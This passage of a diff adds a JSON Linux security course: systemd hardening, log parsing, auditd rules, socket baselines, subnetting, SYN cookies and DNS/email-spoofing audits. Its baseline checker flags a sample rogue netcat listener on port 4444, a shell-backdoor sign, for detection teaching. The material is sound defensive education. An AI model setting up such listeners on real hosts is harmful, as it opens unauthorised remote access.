+                "content": "**systemd** is PID 1 on virtually all modern Linux distributions (Ubuntu, Debian, RHEL, Fedora, Arch). It manages services, sockets, mounts, and timers through declarative `.service` unit files in `/etc/systemd/system/` (admin overrides) and `/usr/lib/systemd/system/` (vendor defaults).\n\nA service unit has three core sections:\n- `[Unit]`: Metadata and ordering (`Description=`, `After=network-online.target`, `Wants=`).\n- `[Service]`: Execution and security controls (`ExecStart=`, `User=`, `Restart=on-failure`, sandboxing directives).\n- `[Install]`: Enables the service at boot (`WantedBy=multi-user.target`)."
+              },
+              {
+                "type": "explanation",
+                "header": "Hardening Daemons with systemd Sandboxing",
+                "content": "Even if an attacker finds a Remote Code Execution (RCE) bug in a network daemon, systemd can trap them inside a tight kernel sandbox without requiring containers:\n\n- `User=appuser` or `DynamicUser=yes`: Never run application code as `root`.\n- `NoNewPrivileges=true`: Prevents the process and its children from gaining privileges via SUID binaries or file capabilities.\n- `ProtectSystem=strict`: Mounts the entire filesystem read-only except paths explicitly whitelisted in `ReadWritePaths=`.\n- `ProtectHome=true`: Makes `/home`, `/root`, and `/run/user` completely inaccessible.\n- `PrivateTmp=true`: Gives the service its own isolated `/tmp` mount namespace.\n- `CapabilityBoundingSet=`: Drops all Linux capabilities (or keeps only `CAP_NET_BIND_SERVICE`).\n- `SystemCallFilter=@system-service`: Applies a **seccomp-bpf** filter blocking dangerous syscalls like `ptrace` or `mount`.\n\nYou can grade every running service's exposure score (0.0 SAFE to 10.0 UNSAFE) with `systemd-analyze security <service>`."
+              },
+              {
+                "type": "diagram",
+                "header": "systemd Service Sandbox Boundaries",
+                "caption": "Layered kernel restrictions applied by systemd before invoking ExecStart.",
+                "content": "flowchart LR\n    Host[\"Host OS (/etc, /home, /root)\"] -->|\"ProtectSystem=strict<br/>ProtectHome=true\"| RO[\"Read-Only / Hidden\"]\n    Host -->|\"PrivateTmp=true\"| Tmp[\"Private /tmp Namespace\"]\n    Host -->|\"NoNewPrivileges=true<br/>CapabilityBoundingSet=\"| Caps[\"Zero Extra Privileges\"]\n    RO --> Svc[\"Sandboxed Daemon\"]\n    Tmp --> Svc\n    Caps --> Svc"
+              },
+              {
+                "type": "code",
+                "header": "systemd Unit Security Exposure Scorer",
+                "language": "python",
+                "content": "# Evaluate a systemd .service unit file against key hardening directives\n\nHARDENING_CHECKS = [\n    (\"User\", lambda v: v != \"root\", 2.0, \"Runs as non-root user\"),\n    (\"NoNewPrivileges\", lambda v: v.lower() in (\"true\", \"yes\"), 2.0, \"Blocks SUID/capability escalation\"),\n    (\"ProtectSystem\", lambda v: v in (\"full\", \"strict\"), 2.0, \"Mounts OS directories read-only\"),\n    (\"ProtectHome\", lambda v: v.lower() in (\"true\", \"yes\", \"read-only\"), 1.5, \"Isolates /home and /root\"),\n    (\"PrivateTmp\", lambda v: v.lower() in (\"true\", \"yes\"), 1.0, \"Provides isolated /tmp\"),\n    (\"CapabilityBoundingSet\", lambda v: \"CAP_SYS_ADMIN\" not in v, 1.5, \"Restricts Linux capabilities\"),\n]\n\nunit_file = \"\"\"\n[Unit]\nDescription=Internal Metrics API\nAfter=network.target\n\n[Service]\nUser=metrics\nExecStart=/usr/bin/python3 /opt/metrics/server.py\nNoNewPrivileges=true\nProtectSystem=strict\nReadWritePaths=/var/lib/metrics\nPrivateTmp=true\nRestart=on-failure\n\"\"\"\n\nparsed = {}\nfor line in unit_file.splitlines():\n    if \"=\" in line and not line.strip().startswith(\"#\"):\n        k, v = line.split(\"=\", 1)\n        parsed[k.strip()] = v.strip()\n\nexposure = 10.0\nfor key, predicate, weight, desc in HARDENING_CHECKS:\n    val = parsed.get(key)\n    if val is not None and predicate(val):\n        exposure -= weight\n        print(f\"[PASS] {key:22s} ({desc})\")\n    else:\n        print(f\"[MISS] {key:22s} (+{weight:.1f} exposure) — {desc}\")\n\nrating = \"SAFE\" if exposure <= 2.5 else \"MEDIUM\" if exposure <= 5.5 else \"EXPOSED\"\nprint(f\"\\nExposure Score: {exposure:.1f}/10.0 ({rating})\")"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "If you enable `ProtectSystem=strict` on a web service that writes uploaded files to `/var/lib/myapp/uploads`, what will happen at runtime unless you add another directive, and which directive fixes it?"
+              },
+              {
+                "type": "exercise",
+                "question": "Why should administrators use `systemctl edit myservice.service` (creating a drop-in override in `/etc/systemd/system/myservice.service.d/`) instead of editing `/usr/lib/systemd/system/myservice.service` directly?"
+              }
+            ]
+          },
+          {
+            "title": "System Logging, journald & Log Rotation",
+            "description": "Collect, query, rotate, and forward Linux system and authentication logs so you can reconstruct security incidents reliably.",
+            "concepts": [
+              "Syslog Facilities & Severities",
+              "systemd-journald & journalctl",
+              "Authentication Logs (/var/log/auth.log)",
+              "logrotate Disk Hygiene",
+              "Centralized Log Forwarding"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "Where Linux Records Evidence",
+                "content": "When a server is probed or breached, logs are your primary timeline. Linux uses two complementary logging layers:\n\n1. **systemd-journald**: Captures structured binary logs from the kernel, `systemd`, and stdout/stderr of every service. You query it with `journalctl` — for example, `journalctl -u ssh --since \"2 hours ago\" -p warning`.\n2. **rsyslog / text logs (`/var/log/`)**: Classic plain-text logs organized by syslog **facility** (`auth`, `kern`, `daemon`, `cron`) and **severity** (`emerg` 0 through `debug` 7):\n   - `/var/log/auth.log` (Debian/Ubuntu) or `/var/log/secure` (RHEL): SSH logins, `sudo` invocations, PAM failures.\n   - `/var/log/syslog` or `/var/log/messages`: General system and daemon events.\n   - `/var/log/nginx/` or `/var/log/apache2/`: Web access and error logs."
+              },
+              {
+                "type": "explanation",
+                "header": "Log Rotation and Off-Host Tamper Resistance",
+                "content": "Unbounded logs can fill `/` or `/var` and crash databases or silently stop new security events from being written (a subtle DoS). **`logrotate`** periodically compresses, rotates, and prunes logs according to `/etc/logrotate.d/*`.\n\nCritically, **local logs alone cannot be trusted after a root compromise** because an attacker can wipe `/var/log/auth.log`. Production environments stream logs in real time over TLS (`rsyslog` with RELP/TLS, Fluent Bit, or Vector) to a centralized, append-only **SIEM or log server** where compromised hosts have write-only ingestion privileges and cannot delete historical records."
+              },
+              {
+                "type": "diagram",
+                "header": "Linux Telemetry & Centralized Logging Pipeline",
+                "caption": "Logs flow from kernel and services through journald/rsyslog to both rotated local storage and an off-host SIEM.",
+                "content": "flowchart LR\n    Kernel[\"Kernel & Services\"] --> Journald[\"systemd-journald\"]\n    Journald --> Rsyslog[\"rsyslog / Log Shipper\"]\n    Rsyslog --> Local[\"/var/log/* + logrotate\"]\n    Rsyslog -->|\"TLS Encrypted Stream\"| SIEM[\"Central Append-Only SIEM\"]"
+              },
+              {
+                "type": "code",
+                "header": "Parsing auth.log for SSH Brute-Force & Sudo Activity",
+                "language": "python",
+                "content": "import re\nfrom collections import Counter\n\nAUTH_LOG = \"\"\"\nDec  4 01:10:01 web01 sshd[2011]: Failed password for invalid user admin from 203.0.113.45 port 51234 ssh2\nDec  4 01:10:03 web01 sshd[2012]: Failed password for invalid user root from 203.0.113.45 port 51238 ssh2\nDec  4 01:10:05 web01 sshd[2013]: Failed password for deploy from 203.0.113.45 port 51241 ssh2\nDec  4 01:10:09 web01 sshd[2014]: Failed password for root from 198.51.100.12 port 44110 ssh2\nDec  4 01:10:15 web01 sshd[2015]: Accepted publickey for ops from 10.0.1.5 port 55901 ssh2\nDec  4 01:11:02 web01 sudo:      ops : TTY=pts/0 ; PWD=/home/ops ; USER=root ; COMMAND=/usr/bin/systemctl reload nginx\n\"\"\"\n\nfailed_by_ip = Counter()\nsuccess_logins = []\nsudo_events = []\n\nfor line in AUTH_LOG.strip().splitlines():\n    if m := re.search(r\"Failed password for (?:invalid user )?(\\S+) from (\\S+)\", line):\n        failed_by_ip[m.group(2)] += 1\n    elif m := re.search(r\"Accepted (\\S+) for (\\S+) from (\\S+)\", line):\n        success_logins.append(m.groups())\n    elif m := re.search(r\"sudo:\\s+(\\S+)\\s+:.*COMMAND=(.+)$\", line):\n        sudo_events.append(m.groups())\n\nprint(\"Failed SSH attempts by IP:\")\nfor ip, count in failed_by_ip.most_common():\n    flag = \"  <-- ALERT: Brute-force threshold exceeded\" if count >= 3 else \"\"\n    print(f\"  {ip:16s}: {count}{flag}\")\n\nprint(\"\\nSuccessful logins:\", success_logins)\nprint(\"Sudo commands:\", sudo_events)"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "Write a `journalctl` command to display all log entries for the `sshd.service` unit from the last 24 hours with severity `err` or higher."
+              },
+              {
+                "type": "exercise",
+                "question": "Why is forwarding logs over UDP port 514 insecure for production security telemetry, and what two improvements solve its weaknesses?"
+              }
+            ]
+          },
+          {
+            "title": "System Auditing with auditd & Performance Diagnostics",
+            "description": "Use the Linux Audit subsystem to record kernel-level security events and inspect live sockets, open files, and processes for rogue activity.",
+            "concepts": [
+              "Linux Audit Framework (auditd)",
+              "Syscall & File-Watch Rules",
+              "Network Socket Inspection (ss)",
+              "Open File Diagnostics (lsof)",
+              "Baseline Anomaly Detection"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "Kernel-Level Visibility with auditd",
+                "content": "Standard application logs only record what an application *chooses* to log. If an attacker drops a custom binary and reads `/etc/shadow` directly via `openat()`, no daemon logs it. The **Linux Audit subsystem (`auditd`)** hooks directly into the kernel's syscall interface to record tamper-evident events in `/var/log/audit/audit.log`.\n\nCommon defensive rules in `/etc/audit/rules.d/hardening.rules`:\n- `-w /etc/shadow -p wa -k identity`: Watch `/etc/shadow` for writes (`w`) or attribute changes (`a`) and tag with key `identity`.\n- `-w /etc/sudoers -p wa -k priv_esc`: Alert whenever sudo privileges change.\n- `-a always,exit -F arch=b64 -S execve -k exec_log`: Record every executed binary with its exact arguments, UID, and Audit UID (`auid`, which preserves the original logged-in user even after `sudo su`)."
+              },
+              {
+                "type": "explanation",
+                "header": "Live Triage with ss, lsof, and ps",
+                "content": "When investigating suspected compromise or performance degradation, compare live system state against your known-good baseline:\n- `ss -tulpn`: Lists all listening TCP/UDP sockets, bound interfaces (`127.0.0.1` vs. `0.0.0.0`), and owning PIDs. A database bound to `0.0.0.0:5432` instead of `127.0.0.1:5432` is an immediate exposure finding.\n- `lsof -i` / `lsof +L1`: Shows open network connections and unlinked-but-still-open files (a favorite malware trick to hide binaries on disk).\n- `ps auxf`: Displays the full process hierarchy so unexpected child processes (like `/bin/sh` spawned by `nginx`) stand out immediately."
+              },
+              {
+                "type": "diagram",
+                "header": "Kernel Audit & Live Socket Triage Flow",
+                "caption": "How auditd captures syscall events inside the kernel independently of user-space applications.",
+                "content": "flowchart LR\n    Proc[\"User Process calls openat/execve\"] --> Kernel[\"Linux Kernel Syscall Hook\"]\n    Kernel --> Match{\"Matches audit rule?\"}\n    Match -->|Yes| Auditd[\"auditd Daemon\"]\n    Auditd --> Log[\"/var/log/audit/audit.log\"]\n    Log --> Search[\"ausearch / SIEM Alert\"]\n    Match -->|No| Continue[\"Normal Execution\"]"
+              },
+              {
+                "type": "code",
+                "header": "Listening Socket Baseline Comparator",
+                "language": "python",
+                "content": "# Compare live `ss -tulpn`-style listening sockets against an approved host baseline\n\nAPPROVED_LISTENERS = {\n    (\"tcp\", \"0.0.0.0\", 22, \"sshd\"),\n    (\"tcp\", \"0.0.0.0\", 443, \"nginx\"),\n    (\"tcp\", \"127.0.0.1\", 5432, \"postgres\"),\n}\n\nlive_listeners = [\n    (\"tcp\", \"0.0.0.0\", 22, \"sshd\"),\n    (\"tcp\", \"0.0.0.0\", 443, \"nginx\"),\n    (\"tcp\", \"0.0.0.0\", 5432, \"postgres\"),   # Misconfigured: exposed on all interfaces!\n    (\"tcp\", \"0.0.0.0\", 4444, \"nc\"),         # Rogue listener!\n]\n\nfor sock in live_listeners:\n    proto, addr, port, proc = sock\n    if sock in APPROVED_LISTENERS:\n        print(f\"[OK]       {proto} {addr}:{port} ({proc})\")\n    elif any(p == port and pr == proc for _, _, p, pr in APPROVED_LISTENERS):\n        print(f\"[EXPOSED]  {proto} {addr}:{port} ({proc}) — bound to unexpected interface!\")\n    else:\n        print(f\"[ROGUE]    {proto} {addr}:{port} ({proc}) — NOT in approved baseline!\")"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "Why is the `auid` (Audit UID) field in `auditd` logs more reliable for accountability than `uid` when an administrator uses `sudo su -`?"
+              },
+              {
+                "type": "exercise",
+                "question": "You run `ss -tulpn` on a web server and see `0.0.0.0:6379` owned by `redis-server`. Why is this dangerous, and what single configuration change fixes it at the application layer?"
+              }
+            ]
+          }
+        ],
+        "quiz": [
+          {
+            "question": "What does `set -o pipefail` do in a Bash script?",
+            "options": [
+              "Prevents pipes from using more than 64 KB of memory",
+              "Makes a pipeline return the exit status of the rightmost command that failed (non-zero), rather than only the last command",
+              "Redirects stderr into the pipe automatically",
+              "Terminates the script if any variable is unset"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "By default, Bash returns the exit code of only the last command in a pipeline, masking upstream failures. `pipefail` surfaces any non-zero exit code in the chain."
+          },
+          {
+            "question": "Which `systemd` service directive prevents a compromised daemon from escalating privileges via SUID binaries?",
+            "options": [
+              "PrivateTmp=true",
+              "NoNewPrivileges=true",
+              "Restart=always",
+              "ProtectHostname=true"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "`NoNewPrivileges=true` sets the kernel `PR_SET_NO_NEW_PRIVS` flag so `execve()` will never honor SUID/SGID bits or file capabilities."
+          },
+          {
+            "question": "Why should scripts create temporary files with `mktemp` instead of writing to `/tmp/app.tmp`?",
+            "options": [
+              "`mktemp` compresses files automatically",
+              "`mktemp` creates a unique, mode `0600` file atomically, preventing symlink race attacks",
+              "`/tmp/app.tmp` is read-only by default",
+              "`mktemp` stores files in `/etc` instead of `/tmp`"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "Predictable filenames in world-writable `/tmp` allow attackers to plant symlinks to sensitive files before the script opens them."
+          },
+          {
+            "question": "Which command lists all listening TCP and UDP sockets along with their owning process names and PIDs?",
+            "options": [
+              "df -h",
+              "ss -tulpn",
+              "lsblk -f",
+              "chmod -R"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "`ss -tulpn` displays TCP (`-t`), UDP (`-u`), listening (`-l`), process (`-p`), and numeric port (`-n`) socket information."
+          },
+          {
+            "question": "What does the `auditd` rule `-w /etc/sudoers -p wa -k sudo_changes` monitor?",
+            "options": [
+              "Every read of `/etc/sudoers`",
+              "Writes and attribute changes to `/etc/sudoers`, tagged with the search key `sudo_changes`",
+              "Network connections initiated by `sudo`",
+              "Failed SSH logins by users in `/etc/sudoers`"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "`-w` sets a file watch, `-p wa` filters for write (`w`) and attribute (`a`) changes, and `-k` attaches a searchable tag for `ausearch -k sudo_changes`."
+          }
+        ],
+        "project": {
+          "title": "Hardened systemd Service & Log-Alerting Pipeline",
+          "brief": "Package a Python health-check daemon as a sandboxed systemd service, configure `logrotate` hygiene, and build a log-monitoring script that parses authentication events for brute-force bursts and unexpected sudo commands.",
+          "steps": [
+            "Write a minimal systemd `.service` unit file applying `DynamicUser=yes`, `NoNewPrivileges=true`, `ProtectSystem=strict`, `ProtectHome=true`, `PrivateTmp=true`, and `CapabilityBoundingSet=`.",
+            "Run your unit-file security scorer (or `systemd-analyze security`) to confirm an exposure score below 2.5.",
+            "Write a `logrotate` policy for `/var/log/healthcheck/*.log` enforcing weekly rotation, compression, `0640` permissions, and 8 weeks of retention.",
+            "Build a Python log analyzer that ingests sample `auth.log` entries, flags IPs with >= 5 failed SSH attempts in 60 seconds, and outputs structured JSON alerts.",
+            "Document how you would ship these logs over TLS to a central SIEM so local root compromise cannot erase evidence."
+          ],
+          "deliverable": "A hardened `.service` unit file, a `logrotate` config, a Python alert parser, and a short architecture note on centralized log forwarding.",
+          "criteria": [
+            "systemd unit includes at least 6 sandboxing directives and runs without root privileges.",
+            "Logrotate configuration enforces secure file permissions (`create 0640`) and bounded retention.",
+            "Log parser accurately detects brute-force bursts and emits valid JSON alerts.",
+            "Architecture note addresses transport encryption (TLS) and append-only off-host retention."
+          ]
+        }
+      },
+      {
+        "title": "TCP/IP, DNS, HTTP & TLS Internals",
+        "description": "Demystify how packets traverse modern networks—from CIDR subnetting and TCP state machines to recursive DNS resolution, HTTP semantics, and TLS 1.3 cryptography.",
+        "lessons": [
+          {
+            "title": "IPv4/IPv6 Addressing, CIDR Subnetting & Routing",
+            "description": "Master network layering, CIDR subnet math, RFC 1918 private networks, ARP, and longest-prefix-match routing.",
+            "concepts": [
+              "TCP/IP Encapsulation Layers",
+              "CIDR Notation & Subnet Masks",
+              "RFC 1918 Private Address Space",
+              "Longest-Prefix Match Routing",
+              "NAT & Network Segmentation"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "Encapsulation and CIDR Subnetting",
+                "content": "Every network request is wrapped in nested headers as it moves down the **TCP/IP stack**: Application data (HTTP/TLS) -> Transport segment (TCP/UDP ports) -> Internet packet (Source/Dest IP) -> Link frame (Ethernet MAC addresses).\n\nAn IPv4 address is a 32-bit integer written as four octets (`192.168.10.25`). **CIDR (Classless Inter-Domain Routing)** appends a prefix length like `/24`, indicating that the top 24 bits identify the **network** and the remaining 8 bits identify **hosts** ($2^8 - 2 = 254$ usable host addresses, reserving the all-zeros network ID and all-ones broadcast address).\n\n**RFC 1918** reserves three non-routable private ranges for internal networks (`10.0.0.0/8`, `172.16.0.0/12`, `192.168.0.0/16`). Segmenting production into separate subnets (e.g., public DMZ, private app tier, isolated database tier) restricts lateral movement if a single internet-facing host is compromised."
+              },
+              {
+                "type": "explanation",
+                "header": "Routing Tables and Longest-Prefix Match",
+                "content": "When the Linux kernel transmits an IP packet, it inspects the routing table (`ip route show`) and selects the entry with the **longest matching prefix** (most specific subnet). For example, if a table contains `0.0.0.0/0` (default gateway) and `10.20.0.0/16` (VPN tunnel), traffic to `10.20.5.9` matches both, so the `/16` route wins.\n\nWithin the same local Ethernet segment, hosts resolve IPv4 addresses to MAC addresses using **ARP** (or **NDP** in IPv6). Because ARP is unauthenticated on flat LANs, network segmentation (VLANs) and switch-level Dynamic ARP Inspection (DAI) prevent ARP spoofing."
+              },
+              {
+                "type": "diagram",
+                "header": "TCP/IP Packet Encapsulation",
+                "caption": "Each layer wraps the payload from the layer above with its own addressing and control header.",
+                "content": "flowchart LR\n    App[\"Application Payload<br/>(HTTP / TLS)\"] --> TCP[\"TCP Header<br/>(Src/Dst Port, Flags)\"]\n    TCP --> IP[\"IP Header<br/>(Src/Dst IP, TTL)\"]\n    IP --> Eth[\"Ethernet Frame<br/>(Src/Dst MAC, FCS)\"]"
+              },
+              {
+                "type": "code",
+                "header": "CIDR Subnet Calculator & Longest-Prefix-Match Router",
+                "language": "python",
+                "content": "import ipaddress\n\n# 1. Inspect a CIDR block\nnet = ipaddress.ip_network(\"10.42.16.0/22\", strict=False)\nprint(f\"Network: {net}\")\nprint(f\"  Netmask:       {net.netmask}\")\nprint(f\"  Broadcast:     {net.broadcast_address}\")\nprint(f\"  Usable hosts:  {net.num_addresses - 2} ({net.network_address + 1} .. {net.broadcast_address - 1})\")\nprint(f\"  Is private:    {net.is_private}\")\n\n# 2. Split /22 into four /24 tiers (DMZ, App, DB, Ops)\nprint(\"\\nSubnetting into /24 tiers:\")\nfor name, sub in zip([\"DMZ\", \"App\", \"DB\", \"Ops\"], net.subnets(new_prefix=24)):\n    print(f\"  {name:4s}: {sub}\")\n\n# 3. Longest-Prefix-Match routing table lookup\nROUTES = [\n    (ipaddress.ip_network(\"0.0.0.0/0\"), \"eth0 via 203.0.113.1 (Internet)\"),\n    (ipaddress.ip_network(\"10.42.0.0/16\"), \"wg0 via 10.42.0.1 (Corp VPN)\"),\n    (ipaddress.ip_network(\"10.42.18.0/24\"), \"eth1 direct (DB VLAN)\"),\n]\n\ndef route_lookup(dst_ip: str) -> str:\n    ip = ipaddress.ip_address(dst_ip)\n    matches = [r for r in ROUTES if ip in r[0]]\n    best_net, best_hop = max(matches, key=lambda r: r[0].prefixlen)\n    return f\"{dst_ip:15s} -> matched {str(best_net):15s} => {best_hop}\"\n\nprint(\"\\nRouting lookups:\")\nfor target in (\"10.42.18.50\", \"10.42.99.5\", \"8.8.8.8\"):\n    print(\" \", route_lookup(target))"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "Calculate the network address, broadcast address, and number of usable host IPs for `172.16.40.130/26`."
+              },
+              {
+                "type": "exercise",
+                "question": "Why does placing a PostgreSQL database in a private subnet with no public IP and no direct route from the internet dramatically reduce risk compared to relying solely on a strong database password?"
+              }
+            ]
+          },
+          {
+            "title": "TCP vs. UDP, Three-Way Handshake & Connection States",
+            "description": "Understand reliable vs. connectionless transport protocols, TCP handshake mechanics, port states, and how SYN cookies defend against SYN flood DoS attacks.",
+            "concepts": [
+              "TCP Three-Way Handshake",
+              "TCP Flags (SYN, ACK, FIN, RST)",
+              "UDP Connectionless Transport",
+              "SYN Flood & SYN Cookies",
+              "Ephemeral vs. Well-Known Ports"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "TCP Reliability and the Three-Way Handshake",
+                "content": "**TCP (Transmission Control Protocol)** provides ordered, reliable, congestion-controlled byte streams between `(source_ip, source_port)` and `(dest_ip, dest_port)` sockets. Before sending application data, client and server synchronize sequence numbers via the **three-way handshake**:\n\n1. **Client -> Server (`SYN`)**: Client picks an initial sequence number (`ISN_c`) and enters `SYN_SENT`.\n2. **Server -> Client (`SYN-ACK`)**: Server allocates a half-open connection entry (`SYN_RECV`), acknowledges `ISN_c + 1`, and sends its own `ISN_s`.\n3. **Client -> Server (`ACK`)**: Client acknowledges `ISN_s + 1`; both sides enter `ESTABLISHED`.\n\n**UDP**, by contrast, has no handshake, no retransmission, and no connection state — making it fast for DNS queries, VoIP, and QUIC (HTTP/3), but easier to spoof source IPs for **amplification DDoS attacks**."
+              },
+              {
+                "type": "explanation",
+                "header": "SYN Floods and SYN Cookie Defenses",
+                "content": "Because a server normally allocates kernel memory in its `SYN` backlog queue upon receiving a `SYN` packet, an attacker can send thousands of `SYN` packets with spoofed source IPs and never reply with the final `ACK`. Once the backlog fills up, legitimate users are dropped.\n\nLinux defends against this via **SYN cookies** (`net.ipv4.tcp_syncookies = 1`). When the SYN queue fills, the kernel stops allocating state and instead encodes connection parameters (MSS, timestamp, and a keyed cryptographic hash of the 4-tuple) directly into the server's `ISN_s`. Only if a legitimate client echoes `ISN_s + 1` in the final `ACK` does the kernel verify the cookie and allocate a full socket."
+              },
+              {
+                "type": "diagram",
+                "header": "TCP Handshake and Graceful Teardown",
+                "caption": "Sequence of TCP control flags for establishing and cleanly closing a connection.",
+                "content": "sequenceDiagram\n    participant C as Client\n    participant S as Server\n    C->>S: SYN (seq=100)\n    S->>C: SYN-ACK (seq=500, ack=101)\n    C->>S: ACK (seq=101, ack=501)\n    Note over C,S: ESTABLISHED (Encrypted TLS / App Data)\n    C->>S: FIN-ACK\n    S->>C: ACK\n    S->>C: FIN-ACK\n    C->>S: ACK (TIME_WAIT)"
+              },
+              {
+                "type": "code",
+                "header": "Simulating a SYN Backlog Queue vs. Stateless SYN Cookies",
+                "language": "python",
+                "content": "import hashlib\nimport hmac\nimport os\n\nSECRET_KEY = os.urandom(32)\n\ndef make_syn_cookie(src_ip: str, src_port: int, dst_port: int, client_seq: int) -> int:\n    msg = f\"{src_ip}:{src_port}:{dst_port}:{client_seq}\".encode()\n    digest = hmac.new(SECRET_KEY, msg, hashlib.sha256).digest()\n    return int.from_bytes(digest[:4], \"big\")\n\ndef verify_syn_cookie(src_ip: str, src_port: int, dst_port: int, ack_num: int, client_seq: int) -> bool:\n    expected = (make_syn_cookie(src_ip, src_port, dst_port, client_seq) + 1) & 0xFFFFFFFF\n    return hmac.compare_digest(str(ack_num), str(expected))\n\n# Simulate 100 spoofed SYNs hitting a server with SYN cookies enabled (0 memory allocated!)\nfor i in range(100):\n    _ = make_syn_cookie(f\"198.51.100.{i}\", 40000 + i, 443, 1000 + i)\nprint(\"Handled 100 spoofed SYNs with 0 bytes of backlog state allocated.\")\n\n# Now a legitimate client completes the 3-way handshake\nclient_ip, c_port, c_seq = \"203.0.113.9\", 52100, 7777\nserver_isn = make_syn_cookie(client_ip, c_port, 443, c_seq)\nclient_ack = (server_isn + 1) & 0xFFFFFFFF\n\nprint(\"Legitimate client ACK valid:\", verify_syn_cookie(client_ip, c_port, 443, client_ack, c_seq))\nprint(\"Forged client ACK valid:    \", verify_syn_cookie(client_ip, c_port, 443, client_ack + 1, c_seq))"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "If you send a TCP `SYN` packet to port 8080 on a server and receive a `RST-ACK` immediately versus no response at all, what does each outcome tell you about the port and any firewall in front of it?"
+              },
+              {
+                "type": "exercise",
+                "question": "Why are UDP-based services like open DNS resolvers or NTP servers commonly abused in reflection/amplification DDoS attacks, whereas TCP services are much harder to abuse for source-IP spoofing?"
+              }
+            ]
+          },
+          {
+            "title": "DNS Resolution, Record Types & DNS Security",
+            "description": "Trace how domain names resolve across the global DNS hierarchy and how DNSSEC, DoT/DoH, and email authentication records (SPF/DMARC) defend against spoofing.",
+            "concepts": [
+              "Recursive vs. Authoritative Resolvers",
+              "DNS Record Types (A, AAAA, CNAME, MX, TXT)",
+              "Cache Poisoning & TTL",
+              "DNSSEC Chain of Trust",
+              "DNS over HTTPS / TLS (DoH / DoT)"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "How Recursive DNS Resolution Works",
+                "content": "When your browser looks up `api.example.com`, your OS stub resolver queries a **recursive resolver** (e.g., corporate DNS, ISP, or `1.1.1.1`). If the answer is not cached (within its **TTL**), the recursive resolver walks the hierarchy:\n\n1. Queries a **Root** nameserver (`.`), which refers it to the `.com` **TLD** nameserver.\n2. Queries the `.com` TLD nameserver, which refers it to `example.com`'s **Authoritative** nameserver.\n3. Queries the Authoritative nameserver and caches the returned record (`A` for IPv4, `AAAA` for IPv6, `CNAME` alias, `MX` mail server, or `TXT` metadata)."
+              },
+              {
+                "type": "explanation",
+                "header": "Securing DNS Integrity and Privacy",
+                "content": "Classic DNS runs in plaintext over UDP port 53, creating two distinct risks:\n- **Spoofing / Cache Poisoning (Integrity)**: An on-path or off-path attacker injects a forged IP address for `bank.example.com` into a resolver's cache. **DNSSEC** solves this by cryptographically signing DNS zone records with asymmetric keys chained from the Root zone down to the domain.\n- **Eavesdropping / Tracking (Confidentiality)**: Local Wi-Fi operators and ISPs can observe every domain you visit. **DNS over TLS (DoT, port 853)** and **DNS over HTTPS (DoH, port 443)** encrypt the stub-to-resolver hop.\n\nAdditionally, DNS `TXT` records carry critical email-spoofing defenses: **SPF** (authorized sending IPs), **DKIM** (public keys for email signatures), and **DMARC** (policy telling receivers to quarantine or reject spoofed mail)."
+              },
+              {
+                "type": "diagram",
+                "header": "Recursive DNS Resolution Sequence",
+                "caption": "How a recursive resolver iteratively queries Root, TLD, and Authoritative nameservers on a cache miss.",
+                "content": "sequenceDiagram\n    participant Stub as Client Stub\n    participant Rec as Recursive Resolver\n    participant Root as Root NS\n    participant TLD as .com TLD NS\n    participant Auth as example.com Auth NS\n    Stub->>Rec: Query A api.example.com\n    Rec->>Root: Where is api.example.com?\n    Root-->>Rec: Ask .com TLD NS\n    Rec->>TLD: Where is api.example.com?\n    TLD-->>Rec: Ask example.com Auth NS\n    Rec->>Auth: A record for api.example.com?\n    Auth-->>Rec: 93.184.216.34 (TTL 300)\n    Rec-->>Stub: 93.184.216.34"
+              },
+              {
+                "type": "code",
+                "header": "DNS Security Policy Auditor (SPF, DMARC & DNSSEC)",
+                "language": "python",
+                "content": "# Audit domain DNS records for email-spoofing protection (SPF/DMARC) and DNSSEC presence\n\ndomains = {\n    \"secure-corp.example\": {\n        \"DNSSEC\": True,\n        \"TXT\": [\n            \"v=spf1 ip4:203.0.113.0/24 -all\",\n            \"v=DMARC1; p=reject; rua=mailto:dmarc@secure-corp.example\",\n        ],\n    },\n    \"legacy-shop.example\": {\n        \"DNSSEC\": False,\n        \"TXT\": [\n            \"v=spf1 include:_spf.mail.example ~all\",\n        ],\n    },\n}\n\ndef audit_domain(name: str, records: dict):\n    issues = []\n    if not records.get(\"DNSSEC\"):\n        issues.append(\"MEDIUM: DNSSEC not enabled (vulnerable to cache poisoning)\")\n    txts = records.get(\"TXT\", [])\n    spf = next((t for t in txts if t.startswith(\"v=spf1\")), None)\n    dmarc = next((t for t in txts if t.startswith(\"v=DMARC1\")), None)\n    if not spf:\n        issues.append(\"HIGH: Missing SPF record\")\n    elif \"-all\" not in spf:\n        issues.append(\"LOW: SPF uses softfail (~all) instead of hardfail (-all)\")\n    if not dmarc:\n        issues.append(\"HIGH: Missing DMARC policy — domain can be spoofed in phishing\")\n    elif \"p=none\" in dmarc:\n        issues.append(\"MEDIUM: DMARC is in monitoring-only mode (p=none)\")\n    print(f\"Domain: {name}\")\n    if not issues:\n        print(\"  [PASS] Strong DNSSEC + SPF (-all) + DMARC (reject) posture\")\n    for i in issues:\n        print(f\"  [WARN] {i}\")\n\nfor domain, recs in domains.items():\n    audit_domain(domain, recs)"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "Explain the difference between what **DNSSEC** protects and what **DoH/DoT** protects. Can you have DoH without DNSSEC, and what risk remains if you do?"
+              },
+              {
+                "type": "exercise",
+                "question": "What `dig` command would you run to query the `TXT` records of `example.com` directly against Cloudflare's resolver (`1.1.1.1`)?"
+              }
+            ]
+          },
+          {
